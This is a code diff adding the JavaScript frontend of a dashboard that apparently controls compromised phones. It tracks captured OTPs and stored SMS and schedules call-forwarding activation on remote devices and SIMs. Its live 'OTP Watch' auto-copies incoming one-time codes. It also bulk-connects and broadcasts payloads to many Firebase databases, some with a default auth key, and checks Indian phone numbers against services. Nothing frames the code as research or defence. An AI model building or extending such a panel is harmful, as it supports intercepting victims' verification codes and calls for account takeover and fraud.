+          <td><button class="btn bp2 bxs" onclick="quickCheck('${esc(svc)}','${esc(n.number)}')">▶ Check</button></td>
+        </tr>`).join('')}</tbody></table></div>`;
+  } catch (e) { document.getElementById('fresh-out').innerHTML = `<div style="color:var(--red);padding:14px">${esc(e.message)}</div>`; }
+}
+
+async function quickCheck(svc, num) {
+  notify(`Checking +91${num} on ${svc}…`);
+  try { const r = await api('/api/check', { method: 'POST', body: JSON.stringify({ service: svc, number: num }) }); notify(`${num}: ${r.verdict}`, r.verdict === 'ACTIVE' ? 'ok' : 'warn'); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+// ═══════════════════════════════════════════════════════
+// ANALYTICS
+// ═══════════════════════════════════════════════════════
+async function loadAnalytics() {
+  try {
+    const [ov, tl, cs, db, fwdSt, smsSt] = await Promise.allSettled([
+      api('/api/v3/analytics/overview'),
+      api('/api/v3/analytics/timeline?hours=48'),
+      api('/api/cache/stats'),
+      api('/api/ops/db-info'),
+      api('/api/v3/analytics/forward-stats'),
+      api('/api/v3/analytics/sms-stats'),
+    ]);
+
+    if (tl.status === 'fulfilled') {
+      const data = tl.value.timeline || [];
+      const max = Math.max(...data.map(d => d.count), 1);
+      document.getElementById('an-chart').innerHTML = `
+        <div class="bar-chart" style="height:98px;gap:2px">
+          ${data.map(d => `<div style="flex:1;display:flex;flex-direction:column;align-items:center;gap:1px" title="${d.hour}: ${d.count}">
+            <div class="bar" style="height:${Math.round(d.count / max * 86) + 2}px"></div>
+            <div class="bar-lbl">${(d.hour || '').slice(11, 13) || ''}</div>
+          </div>`).join('')}
+        </div>`;
+    }
+
+    if (ov.status === 'fulfilled') {
+      const d = ov.value;
+      const svcs = d.top_services || [];
+      const maxC = svcs[0]?.count || 1;
+      document.getElementById('an-svcs').innerHTML = svcs.slice(0, 10).map(s => `
+        <div style="display:flex;align-items:center;gap:8px;padding:4px 0;border-top:1px solid rgba(255,255,255,.04)">
+          <span style="flex:1;font-size:11px">${esc(s.service)}</span>
+          <div style="flex:2"><div class="prog"><div class="prog-f pblue" style="width:${Math.round(s.count / maxC * 100)}%"></div></div></div>
+          <span style="font-size:10px;color:var(--tx3)">${s.count}</span>
+        </div>`).join('') || '<div class="empty">No data</div>';
+
+      const act = d.verdict_active || 0, emp = d.verdict_empty || 0, tot = act + emp || 1;
+      const ap = Math.round(act / tot * 100);
+      document.getElementById('an-donut').innerHTML = `
+        <div style="margin-bottom:8px"><div style="display:flex;justify-content:space-between;font-size:11px;margin-bottom:3px"><span>Active</span><span style="color:var(--green)">${fmt(act)} (${ap}%)</span></div><div class="prog"><div class="prog-f pgreen" style="width:${ap}%"></div></div></div>
+        <div><div style="display:flex;justify-content:space-between;font-size:11px;margin-bottom:3px"><span>Empty</span><span style="color:var(--red)">${fmt(emp)} (${100 - ap}%)</span></div><div class="prog"><div class="prog-f pred" style="width:${100 - ap}%"></div></div></div>
+        <div style="margin-top:12px;background:var(--s0);border-radius:7px;padding:9px">
+          ${[['OTPs Captured', d.otp_captured],['SMS Stored', d.sms_stored_total],['Avg Check ms', d.avg_check_response_ms + 'ms'],['Checks 24h', d.active_last_24h],['Fwd Commands', d.call_forward_commands],['FB Accounts', d.firebase_accounts]].map(([k,v]) =>
+            `<div style="display:flex;justify-content:space-between;padding:3px 0;border-top:1px solid rgba(255,255,255,.03);font-size:11px"><span style="color:var(--tx3)">${k}</span><span>${fmt(v)}</span></div>`).join('')}
+        </div>`;
+    }
+
+    if (smsSt.status === 'fulfilled') {
+      const d = smsSt.value;
+      document.getElementById('an-sms').innerHTML = `
+        <div style="margin-bottom:8px"><div style="display:flex;justify-content:space-between;font-size:11px;margin-bottom:3px"><span>OTP Rate</span><span style="color:var(--orange)">${d.otp_rate}%</span></div><div class="prog"><div class="prog-f" style="width:${d.otp_rate}%;background:var(--orange)"></div></div></div>
+        <div style="background:var(--s0);border-radius:7px;padding:9px">
+          <div style="font-size:10px;font-weight:700;color:var(--tx3);margin-bottom:6px">TOP SENDERS</div>
+          ${(d.top_senders || []).slice(0,6).map(s => `<div style="display:flex;justify-content:space-between;padding:2px 0;border-top:1px solid rgba(255,255,255,.03);font-size:11px"><span>${esc(s.sender)}</span><span>${s.count}</span></div>`).join('')}
+        </div>`;
+    }
+
+    if (fwdSt.status === 'fulfilled') {
+      const d = fwdSt.value;
+      document.getElementById('an-fwd').innerHTML = (d.by_action || []).map(a =>
+        `<div style="display:flex;justify-content:space-between;padding:5px 0;border-top:1px solid rgba(255,255,255,.04);font-size:12px"><span class="b ${a.action==='ACTIVATE'?'bg':a.action==='DEACTIVATE'?'br':'bb'}">${esc(a.action)}</span><span>${a.total} total · ${a.sent} sent</span></div>`
+      ).join('') || '<div class="empty">No forwarding commands yet</div>';
+    }
+
+    // DB + cache combined
+    let dbHtml = '';
+    if (cs.status === 'fulfilled') {
+      dbHtml += Object.entries(cs.value).slice(0, 6).map(([k, v]) =>
+        `<div style="display:flex;justify-content:space-between;padding:3px 0;border-top:1px solid rgba(255,255,255,.03);font-size:11px"><span style="color:var(--tx3)">${esc(k)}</span><span>${esc(String(v))}</span></div>`).join('');
+    }
+    if (db.status === 'fulfilled') {
+      const counts = db.value.table_row_counts || db.value;
+      dbHtml += Object.entries(counts).slice(0, 15).map(([k, v]) =>
+        `<div style="display:flex;justify-content:space-between;padding:2px 0;border-top:1px solid rgba(255,255,255,.025);font-size:10px"><span class="mono" style="color:var(--tx3)">${esc(k)}</span><span style="color:var(--tx2)">${fmt(v)}</span></div>`).join('');
+    }
+    document.getElementById('an-db').innerHTML = dbHtml || '<div class="empty">No data</div>';
+  } catch (e) { console.error('analytics', e); }
+}
+
+// ═══════════════════════════════════════════════════════
+// AUDIT
+// ═══════════════════════════════════════════════════════
+async function loadAudit() {
+  const lim = document.getElementById('audit-lim').value;
+  try {
+    const r = await api(`/api/audit?limit=${lim}`);
+    D.allAudit = r.rows || r || [];
+    filterAudit();
+  } catch (e) { document.getElementById('audit-feed').innerHTML = `<div style="color:var(--red)">${esc(e.message)}</div>`; }
+}
+
+function filterAudit() {
+  const q = (document.getElementById('audit-q').value || '').toLowerCase();
+  const list = q ? D.allAudit.filter(r => (r.action + r.detail).toLowerCase().includes(q)) : D.allAudit;
+  document.getElementById('audit-feed').innerHTML = list.map(r => `
+    <div class="aline">
+      <span class="at">${short(r.at)}</span>
+      <span class="aa">${esc(r.action)}</span>
+      <span class="ad">${esc(r.detail)}</span>
+    </div>`).join('') || '<div class="empty">No entries</div>';
+}
+
+// ═══════════════════════════════════════════════════════
+// SCHEDULER
+// ═══════════════════════════════════════════════════════
+function initSched() { loadSchedList(); if (D.devices.length) loadDevices(); }
+
+async function schedCmd() {
+  const device_key = document.getElementById('sc-dev').value;
+  const run_at_local = document.getElementById('sc-run-at').value;
+  if (!device_key || !run_at_local) { notify('Select device and run time', 'err'); return; }
+  const run_at = new Date(run_at_local).toISOString();
+  const payload = { action: document.getElementById('sc-action').value, forward_number: document.getElementById('sc-num').value.replace(/\D/g, ''), sim: parseInt(document.getElementById('sc-sim').value) || 1 };
+  try {
+    await api('/api/v3/scheduler/add', { method: 'POST', body: JSON.stringify({ device_key, command_type: 'call_forward', payload, run_at }) });
+    notify('Command scheduled', 'ok'); loadSchedList();
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function runDue() {
+  try { const r = await api('/api/v3/scheduler/run-due', { method: 'POST' }); notify(`Executed ${r.count} due commands`, 'ok'); loadSchedList(); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function loadSchedList() {
+  try {
+    const r = await api('/api/v3/scheduler/list');
+    const cmds = r.commands || [];
+    const el = document.getElementById('sc-list');
+    if (!cmds.length) { el.innerHTML = '<div class="empty">No scheduled commands</div>'; return; }
+    el.innerHTML = cmds.map(c => `
+      <div class="sched-row">
+        <div style="display:flex;align-items:center;gap:7px">
+          <span class="b ${c.status === 'pending' ? 'by' : c.status === 'executed' ? 'bg' : c.status === 'error' ? 'br' : 'bgr'}">${esc(c.status)}</span>
+          <span style="font-weight:600;font-size:12px">${esc(c.type)}</span>
+          <span style="font-size:10px;color:var(--tx3)">→ ${short(c.run_at)}</span>
+          ${c.status === 'pending' ? `<button class="btn br2 bxs" style="margin-left:auto" onclick="cancelSched('${esc(c.id)}')">Cancel</button>` : ''}
+        </div>
+        <div style="font-size:10px;color:var(--tx3);margin-top:3px">${esc(c.device_key)} · ${esc(JSON.stringify(c.payload))}</div>
+      </div>`).join('');
+  } catch {}
+}
+
+async function cancelSched(id) {
+  try { await api(`/api/v3/scheduler/${id}`, { method: 'DELETE' }); notify('Cancelled', 'ok'); loadSchedList(); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+// ═══════════════════════════════════════════════════════
+// FIREBASE
+// ═══════════════════════════════════════════════════════
+function initFb() { loadFbAccounts(); loadWorker(); }
+
+async function toggleFbFav(url) {
+  try {
+    const r = await api('/api/v3/accounts/favorites/toggle', { method: 'POST', body: JSON.stringify({ url }) });
+    notify(r.favorite ? 'Added to Favorites ★' : 'Removed from Favorites', 'ok');
+    loadFbAccounts();
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function loadFbAccounts() {
+  try {
+    const [r, fr] = await Promise.all([
+      api('/api/firebase/accounts'),
+      api('/api/v3/accounts/favorites').catch(() => ({ favorites: [] }))
+    ]);
+    const favSet = new Set((fr.favorites || []).map(x => String(x.url_key || x.url || '').toLowerCase()));
+    const accs = (r.accounts || []).sort((a, b) => Number(favSet.has(String(b.database_url || '').toLowerCase())) - Number(favSet.has(String(a.database_url || '').toLowerCase())));
+    document.getElementById('fb-tbl').innerHTML = accs.length
+      ? `<table><thead><tr><th>Fav</th><th>Host</th><th>Database URL</th><th>Updated</th><th></th></tr></thead><tbody>
+        ${accs.map(a => {
+          const isF = favSet.has(String(a.database_url || '').toLowerCase());
+          return `<tr>
+          <td><button class="btn ${isF ? 'bg2' : 'bo2'} bxs" onclick="toggleFbFav('${esc(a.database_url)}')">${isF ? '★' : '☆'}</button></td>
+          <td class="mono" style="font-size:10px">${esc(a.host)}</td>
+          <td style="font-size:10px;color:var(--tx2)">${esc(a.database_url)}</td>
+          <td style="font-size:10px;color:var(--tx4)">${tsAgo(a.updated_at)}</td>
+          <td><button class="btn br2 bxs" onclick="removeFb('${esc(a.host)}')">Remove</button></td>
+        </tr>`;
+        }).join('')}</tbody></table>`
+      : '<div class="empty">No Firebase accounts connected</div>';
+  } catch (e) { document.getElementById('fb-tbl').innerHTML = `<div style="color:var(--red)">${esc(e.message)}</div>`; }
+}
+
+async function pruneDeadFb() {
+  const btn = document.getElementById('fb-prune-btn');
+  if (btn) { btn.disabled = true; btn.textContent = 'Scanning…'; }
+  try {
+    const r = await api('/api/v3/firebase/prune-scan?delete_dead=false', { method: 'POST' });
+    if (!r.dead_count) { notify(`All ${r.healthy_count} accounts are healthy!`, 'ok'); return; }
+    if (confirm(`Found ${r.dead_count} unreachable/unauthorized accounts out of ${r.total}. Remove them from DB?`)) {
+      const dr = await api('/api/v3/firebase/prune-scan?delete_dead=true', { method: 'POST' });
+      notify(`Pruned ${dr.removed} dead account(s)`, 'ok');
+      loadFbAccounts();
+    }
+  } catch (e) { notify(e.message, 'err'); }
+  finally { if (btn) { btn.disabled = false; btn.textContent = '🩺 Scan & Prune Dead'; } }
+}
+
+async function loadCfTemplates() {
+  const el = document.getElementById('cf-tpls');
+  if (!el) return;
+  try {
+    const r = await api('/api/v3/call-forward/templates');
+    const tpls = r.templates || [];
+    el.innerHTML = tpls.map(t => `<span style="display:inline-flex;align-items:center;gap:4px;padding:3px 8px;border-radius:7px;background:rgba(59,130,246,.12);border:1px solid rgba(59,130,246,.3);font-size:10px;cursor:pointer" onclick="const n=document.getElementById('cf-num');if(n)n.value='${esc(t.number)}';const s=document.getElementById('cf-sim');if(s)s.value='${t.sim}';notify('Loaded: ${esc(t.name)}','ok')">📌 ${esc(t.name)} (${esc(t.number)}) <b onclick="event.stopPropagation();delCfTemplate('${esc(t.name)}')" style="color:var(--red);margin-left:3px">×</b></span>`).join('');
+  } catch {}
+}
+
+async function saveCfTemplate() {
+  const num = (document.getElementById('cf-num')?.value || '').trim();
+  const sim = parseInt(document.getElementById('cf-sim')?.value || '1', 10);
+  const name = prompt('Template name (e.g. Office SIM):');
+  if (!name) return;
+  try {
+    await api('/api/v3/call-forward/templates', { method: 'POST', body: JSON.stringify({ name, number: num, sim }) });
+    notify('Template saved', 'ok');
+    loadCfTemplates();
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function delCfTemplate(name) {
+  try { await api(`/api/v3/call-forward/templates/${encodeURIComponent(name)}`, { method: 'DELETE' }); loadCfTemplates(); } catch {}
+}
+
+async function loadWebhooks() {
+  const el = document.getElementById('wh-list');
+  if (!el) return;
+  try {
+    const r = await api('/api/v3/webhooks');
+    const list = r.webhooks || [];
+    el.innerHTML = list.length ? list.map(w => `<div style="display:flex;justify-content:space-between;align-items:center;padding:4px 6px;border-bottom:1px solid rgba(255,255,255,.04);font-size:11px"><span class="mono" style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap;max-width:75%">🔗 ${esc(w.name)} · ${esc(w.url)}</span><button class="btn br2 bxs" onclick="delWebhook(${w.id})">×</button></div>`).join('') : '<div style="font-size:11px;color:var(--tx4)">No webhooks configured</div>';
+  } catch {}
+}
+
+async function addWebhook() {
+  const name = (document.getElementById('wh-name')?.value || '').trim();
+  const url = (document.getElementById('wh-url')?.value || '').trim();
+  if (!name || !url) { notify('Enter webhook name & URL', 'err'); return; }
+  try {
+    await api('/api/v3/webhooks', { method: 'POST', body: JSON.stringify({ name, url, otp_only: false }) });
+    notify('Webhook added', 'ok');
+    document.getElementById('wh-name').value = document.getElementById('wh-url').value = '';
+    loadWebhooks();
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function delWebhook(id) {
+  try { await api(`/api/v3/webhooks/${id}`, { method: 'DELETE' }); loadWebhooks(); } catch {}
+}
+
+async function purgeOldRecords() {
+  const days = parseInt(document.getElementById('ret-days')?.value || '30', 10);
+  if (!confirm(`Purge stored SMS/audit records older than ${days} days?`)) return;
+  try {
+    const r = await api(`/api/v3/maintenance/purge?days=${days}`, { method: 'POST' });
+    notify(`Purged SMS:${r.purged.sms_body_store} Feed:${r.purged.sms_event_feed} Audit:${r.purged.audit_log}`, 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function addFbBulk() {
+  const raw = document.getElementById('fb-bulk-urls').value.trim();
+  const auth = (document.getElementById('fb-bulk-auth').value || '123').trim() || '123';
+  const btn = document.getElementById('fb-bulk-btn');
+  const urls = raw.split(/[\s,;]+/).map(s => s.trim()).filter(Boolean);
+  if (!urls.length) { notify('Paste at least one Firebase URL', 'err'); return; }
+  if (btn) { btn.disabled = true; btn.textContent = 'Connecting…'; }
+  try {
+    const r = await api('/api/v1/accounts/bulk', { method: 'POST', body: JSON.stringify({ urls, auth_key: auth }) });
+    notify(`Connected ${r.saved_count || 0} Firebase account(s)`, 'ok');
+    document.getElementById('fb-bulk-urls').value = '';
+    loadFbAccounts();
+  } catch (e) { notify(e.message, 'err'); }
+  finally { if (btn) { btn.disabled = false; btn.textContent = '⚡ Bulk Connect'; } }
+}
+
+async function addFb() {
+  const url = document.getElementById('fb-url').value.trim();
+  const auth = document.getElementById('fb-auth').value.trim();
+  if (!url || !auth) { notify('Enter URL and auth key', 'err'); return; }
+  try {
+    await api('/api/firebase/accounts', { method: 'POST', body: JSON.stringify({ database_url: url, auth_key: auth }) });
+    notify('Account added', 'ok');
+    document.getElementById('fb-url').value = document.getElementById('fb-auth').value = '';
+    loadFbAccounts();
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function removeFb(host) {
+  if (!confirm(`Remove ${host}?`)) return;
+  try { await api(`/api/firebase/accounts/${encodeURIComponent(host)}`, { method: 'DELETE' }); notify('Removed', 'ok'); loadFbAccounts(); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function pollNow() {
+  try { await api('/api/firebase/poll-now', { method: 'POST' }); notify('Poll triggered', 'ok'); setTimeout(loadWorker, 2000); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function loadWorker() {
+  try {
+    const r = await api('/api/firebase/worker-status');
+    document.getElementById('fb-worker').innerHTML = Object.entries(r).slice(0, 15).map(([k, v]) =>
+      `<div style="display:flex;justify-content:space-between;padding:4px 0;border-top:1px solid rgba(255,255,255,.025);font-size:11px"><span style="color:var(--tx3)">${esc(k)}</span><span>${esc(String(v))}</span></div>`
+    ).join('');
+  } catch {}
+}
+
+async function fbBroadcast() {
+  const node = document.getElementById('bc-node').value.trim();
+  let payload;
+  try { payload = JSON.parse(document.getElementById('bc-payload').value); }
+  catch { notify('Invalid JSON payload', 'err'); return; }
+  if (!node || node.includes('..')) { notify('Invalid node path', 'err'); return; }
+  if (!confirm(`Broadcast to ALL Firebase accounts at node:\n${node}`)) return;
+  try {
+    const r = await api('/api/v3/firebase/broadcast', { method: 'POST', body: JSON.stringify({ node, payload }) });
+    notify(`Broadcast: ${r.success}/${r.total} accounts succeeded`, 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ═══════════════════════════════════════════════════════
+// TELEGRAM
+// ═══════════════════════════════════════════════════════
+function initTg() { loadTgStatus(); loadBlockedProviders(); loadProviders(); loadWatches(); }
+
+async function loadTgStatus() {
+  try {
+    const r = await api('/api/telegram/status');
+    document.getElementById('tg-status').innerHTML = Object.entries(r).slice(0, 12).map(([k, v]) =>
+      `<div style="display:flex;justify-content:space-between;padding:5px 0;border-top:1px solid rgba(255,255,255,.025);font-size:12px">
+        <span style="color:var(--tx3)">${esc(k)}</span>
+        <span>${typeof v === 'boolean' ? (v ? '<span class="b bg">Yes</span>' : '<span class="b br">No</span>') : esc(String(v))}</span>
+      </div>`).join('');
+  } catch (e) { document.getElementById('tg-status').innerHTML = `<div style="color:var(--red)">${esc(e.message)}</div>`; }
+}
+
+async function tgTest() {
+  try { await api('/api/telegram/test', { method: 'POST', body: JSON.stringify({}) }); notify('Test message sent', 'ok'); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function loadProviders() {
+  try {
+    const r = await api('/api/telegram/providers');
+    D.provs = r.providers || [];
+    renderProviders();
+  } catch {}
+}
+
+function renderProviders() {
+  document.getElementById('tg-provs').innerHTML = D.provs.length
+    ? D.provs.map((p, i) => `
+      <div style="display:flex;align-items:center;justify-content:space-between;padding:5px 0;border-top:1px solid rgba(255,255,255,.04)">
+        <span style="font-size:12px">${esc(p.sender)}</span>
+        <div class="tgw" onclick="D.provs[${i}].selected=!D.provs[${i}].selected;renderProviders()">
+          <div class="tg ${p.selected ? 'on' : ''}"></div>
+        </div>
+      </div>`).join('')
+    : '<div class="empty">No providers. Click Auto-Discover.</div>';
+}
+
+async function saveProviders() {
+  const sel = D.provs.filter(p => p.selected).map(p => p.sender);
+  try { await api('/api/telegram/providers', { method: 'PUT', body: JSON.stringify({ senders: sel }) }); notify(`${sel.length} providers saved`, 'ok'); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function discoverProviders() {
+  notify('Discovering providers from SMS history…');
+  try { await api('/api/telegram/providers/discover', { method: 'POST', body: JSON.stringify({ senders: [] }) }); notify('Discovery triggered', 'ok'); setTimeout(loadProviders, 1500); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function loadWatches() {
+  try {
+    const r = await api('/api/devices/inventory');
+    const devs = (r.devices || []).slice(0, 50);
+    document.getElementById('tg-watches').innerHTML = devs.length
+      ? `<div class="tbl"><table><thead><tr><th>Device</th><th>Alias</th><th>Phone</th><th>Watch Alerts</th></tr></thead><tbody>
+        ${devs.map(d => `<tr>
+          <td class="mono" style="font-size:10px">${esc(d.id)}</td>
+          <td>${esc(d.alias || d.name || '—')}</td>
+          <td class="mono">${esc(d.phone || '—')}</td>
+          <td><div class="tgw" onclick="toggleWatch('${esc(d.device_key)}',${!d.watched})"><div class="tg ${d.watched ? 'on' : ''}"></div></div></td>
+        </tr>`).join('')}</tbody></table></div>`
+      : '<div class="empty">No devices</div>';
+  } catch (e) { document.getElementById('tg-watches').innerHTML = `<div style="color:var(--red)">${esc(e.message)}</div>`; }
+}
+
+async function toggleWatch(key, enable) {
+  try { await api('/api/devices/watch', { method: 'PUT', body: JSON.stringify({ device_key: key, enabled: enable }) }); notify(enable ? 'Watch enabled' : 'Watch disabled', 'ok'); loadWatches(); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+// ═══════════════════════════════════════════════════════
+// SETTINGS
+// ═══════════════════════════════════════════════════════
+function initSettings() { loadSysInfo(); loadPresets(); loadAlertState(); }
+
+async function loadSysInfo() {
+  try {
+    const r = await api('/api/v3/system/info');
+    document.getElementById('set-sys').innerHTML = Object.entries(r).filter(([k]) => k !== 'table_row_counts').map(([k, v]) =>
+      `<div style="display:flex;justify-content:space-between;padding:5px 0;border-top:1px solid rgba(255,255,255,.025);font-size:12px"><span style="color:var(--tx3)">${esc(k)}</span><span style="font-weight:600">${esc(String(v))}</span></div>`
+    ).join('');
+    document.getElementById('sys-ver').textContent = `PRO X V3 · ${r.version || ''}`;
+  } catch {}
+}
+
+async function loadAlertState() {
+  try {
+    const r = await api('/api/settings');
+    const paused = r.alerts_paused === true || r.settings?.alerts_paused === 'true';
+    document.getElementById('tg-alerts').classList.toggle('on', paused);
+  } catch {}
+}
+
+async function toggleAlerts() {
+  const t = document.getElementById('tg-alerts');
+  t.classList.toggle('on');
+  const paused = t.classList.contains('on');
+  try { await api('/api/settings', { method: 'PUT', body: JSON.stringify({ key: 'alerts_paused', value: paused ? 'true' : 'false' }) }); notify(paused ? 'Alerts paused' : 'Alerts resumed', 'ok'); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function doVacuum() {
+  try { await api('/api/ops/vacuum', { method: 'POST' }); notify('Vacuum complete', 'ok'); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function clearCache() {
+  if (!confirm('Clear all cached check results?')) return;
+  try { await api('/api/cache', { method: 'DELETE' }); notify('Cache cleared', 'ok'); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function loadPresets() {
+  try {
+    const r = await api('/api/presets');
+    const presets = r.presets || [];
+    document.getElementById('presets-list').innerHTML = presets.length
+      ? presets.map(p => `
+        <div style="display:flex;align-items:center;gap:7px;padding:5px 0;border-top:1px solid rgba(255,255,255,.04)">
+          <span style="font-weight:600;font-size:12px">${esc(p.name)}</span>
+          <span style="font-size:10px;color:var(--tx3)">${(p.services || []).length} services</span>
+          <button class="btn br2 bxs" style="margin-left:auto" onclick="deletePreset('${esc(p.name)}')">✕</button>
+        </div>`).join('')
+      : '<div class="empty" style="padding:14px">No presets saved</div>';
+  } catch {}
+}
+
+async function savePreset() {
+  const name = document.getElementById('preset-name').value.trim();
+  if (!name || !D.matSelSvcs.size) { notify('Enter preset name and select services in Matrix view', 'err'); return; }
+  try {
+    await api('/api/presets', { method: 'PUT', body: JSON.stringify({ name, services: [...D.matSelSvcs] }) });
+    notify('Preset saved', 'ok'); loadPresets();
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function deletePreset(name) {
+  try { await api(`/api/presets/${encodeURIComponent(name)}`, { method: 'DELETE' }); notify('Deleted', 'ok'); loadPresets(); }
+  catch (e) { notify(e.message, 'err'); }
+}
+
+async function tcBatch() {
+  const nums = document.getElementById('tc-nums').value.trim();
+  if (!nums) { notify('Enter numbers', 'err'); return; }
+  try {
+    const r = await api(`/api/v3/telecom/batch-lookup?numbers=${encodeURIComponent(nums)}`);
+    const res = r.results || [];
+    document.getElementById('tc-out').innerHTML = res.length
+      ? `<div class="tbl"><table>
+          <thead><tr><th>Number</th><th>Operator</th><th>Circle</th><th>Prefix</th></tr></thead>
+          <tbody>${res.map(x => `<tr>
+            <td class="mono" style="font-weight:700">+91${esc(x.number)}</td>
+            <td>${esc(x.operator)}</td>
+            <td style="color:var(--tx2)">${esc(x.circle)}</td>
+            <td class="mono" style="color:var(--tx3)">${esc(x.prefix)}</td>
+          </tr>`).join('')}</tbody></table></div>`
+      : '<div class="empty">No results</div>';
+  } catch (e) { document.getElementById('tc-out').innerHTML = `<div style="color:var(--red)">${esc(e.message)}</div>`; }
+}
+
+// ═══════════════════════════════════════════════════════
+// V3 EXTRA — Aliases · Tags · Notes · API Keys · 
+//   SSE Metrics · Number Intelligence · OTP Watch ·
+//   Favorites · Check State · SMS Analytics · Config
+// ═══════════════════════════════════════════════════════
+
+// ── Live SSE Metrics strip in topbar ─────────────────
+let sseMetrics = null;
+function startMetricsSSE() {
+  if (sseMetrics) { sseMetrics.close(); sseMetrics = null; }
+  if (!D.token) return;
+  try {
+    sseMetrics = new EventSource(`/api/v3/metrics/stream?token=${encodeURIComponent(D.token)}`);
+    sseMetrics.onmessage = (e) => {
+      try {
+        const d = JSON.parse(e.data);
+        if (d.error) return;
+        // Update overview stats live without full reload
+        if (D.currentView === 'overview') {
+          if (d.total_checks) document.getElementById('s-chk').textContent = fmt(d.total_checks);
+          if (d.active) document.getElementById('s-act').textContent = fmt(d.active);
+          if (d.sms) { document.getElementById('s-sms').textContent = fmt(d.sms); document.getElementById('cnt-sms').textContent = d.sms; }
+          if (d.fwd_commands) document.getElementById('s-fwd').textContent = fmt(d.fwd_commands);
+        }
+        // Update sys-ver with uptime
+        const h = Math.floor(d.uptime / 3600), m = Math.floor((d.uptime % 3600) / 60);
+        document.getElementById('sys-ver').textContent = `PRO X V3 · up ${h}h${m}m`;
+      } catch {}
+    };
+    sseMetrics.onerror = () => { sseMetrics.close(); sseMetrics = null; };
+  } catch {}
+}
+
+// Start SSE when token is saved
+const _origSaveToken = saveToken;
+saveToken = function(v) { _origSaveToken(v); if (v) startMetricsSSE(); };
+
+// ── OTP Live Watch SSE ───────────────────────────────
+let otpWatchSse = null;
+function startOtpWatch(deviceKey = '', sender = '', number = '') {
+  if (otpWatchSse) { otpWatchSse.close(); otpWatchSse = null; }
+  const params = new URLSearchParams();
+  if (D.token) params.set('token', D.token);
+  if (deviceKey) params.set('device_key', deviceKey);
+  if (sender) params.set('sender', sender);
+  if (number) params.set('number', number);
+  otpWatchSse = new EventSource(`/api/v3/otp/watch?${params}`);
+  otpWatchSse.onmessage = (e) => {
+    try {
+      const d = JSON.parse(e.data);
+      if (d.error || !d.otp) return;
+      // Show prominent notification
+      const msg = `🔑 OTP ${d.otp} from ${d.sender} · ${d.device_name || d.device_phone || ''}`;
+      notify(msg, 'ok');
+      navigator.clipboard.writeText(d.otp).catch(() => {});
+      // If otp view is active, inject at top
+      if (D.currentView === 'otp') loadOtp();
+      // Update latest OTP box always
+      const box = document.getElementById('otp-latest-box');
+      const content = document.getElementById('otp-latest-content');
+      if (box && content) {
+        box.style.display = '';
+        content.innerHTML = `
+          <div style="display:flex;align-items:flex-start;gap:14px;flex-wrap:wrap">
+            <div class="sms-otp-box" onclick="navigator.clipboard.writeText('${esc(d.otp)}');notify('Copied','ok')" style="font-size:14px">
+              <span class="sms-otp-code" style="font-size:28px;letter-spacing:6px">${esc(d.otp)}</span>
+              <span class="sms-otp-hint">📋 auto-copied</span>
+            </div>
+            <div>
+              <div style="font-weight:700">${esc(d.sender)}</div>
+              <div style="font-size:11px;color:var(--tx2);margin-top:3px">${esc(d.device_name || '')} · +91${esc(d.device_phone || d.sim0_phone || '')}</div>
+              <div style="font-size:11px;color:var(--tx3);margin-top:2px;max-width:380px">${esc(d.body)}</div>
+            </div>
+          </div>`;
+      }
+    } catch {}
+  };
+  otpWatchSse.onerror = () => {};
+  notify('OTP Watch started — codes auto-copy on arrival', 'ok');
+}
+
+function stopOtpWatch() {
+  if (otpWatchSse) { otpWatchSse.close(); otpWatchSse = null; notify('OTP Watch stopped'); }
+}
+
+// ── Device Aliases Panel ──────────────────────────────
+async function loadAliases() {
+  try {
+    const r = await api('/api/devices/aliases');
+    return r.aliases || [];
+  } catch { return []; }
+}
+
+async function setAlias(device_key, alias) {
+  if (!device_key) return;
+  try {
+    await api('/api/devices/aliases', { method: 'PUT', body: JSON.stringify({ device_key, alias }) });
+    notify(`Alias set: ${alias}`, 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function setNote(device_key, note) {
+  if (!device_key) return;
+  try {
+    await api('/api/devices/notes', { method: 'PUT', body: JSON.stringify({ device_key, note }) });
+    notify('Note saved', 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+async function setTag(device_key, tag) {
+  if (!device_key) return;
+  try {
+    await api(`/api/v3/devices/tags?device_key=${encodeURIComponent(device_key)}&tag=${encodeURIComponent(tag)}`, { method: 'PUT' });
+    notify(`Tag set: ${tag}`, 'ok');
+  } catch (e) { notify(e.message, 'err'); }
+}
+
+// ── Number Intelligence Modal ─────────────────────────
+async function openNumberIntel(number) {
+  const num = number.replace(/\D/g, '');
+  if (num.length < 10) { notify('Invalid number', 'err'); return; }
+  document.getElementById('dm-title').textContent = `Intelligence: +91${num}`;
+  document.getElementById('dm-body').innerHTML = '<div class="loader"><div class="spin"></div><span>Gathering intelligence…</span></div>';
+  document.getElementById('dev-modal').classList.add('on');
+  try {
+    const r = await api(`/api/v3/numbers/intelligence?number=${encodeURIComponent(num)}`);
+    const s = r.summary || {};
+    const t = r.telecom || {};
+    document.getElementById('dm-body').innerHTML = `
+      <div class="g3 mb">
+        <div class="st st-b"><div class="sl">Total Checks</div><div class="sv">${fmt(s.total_checks)}</div></div>
+        <div class="st ${s.last_verdict === 'ACTIVE' ? 'st-g' : 'st-r'}"><div class="sl">Last Verdict</div><div class="sv">${esc(s.last_verdict || '—')}</div></div>
+        <div class="st st-c"><div class="sl">SMS Mentions</div><div class="sv">${fmt(s.sms_mentions)}</div></div>
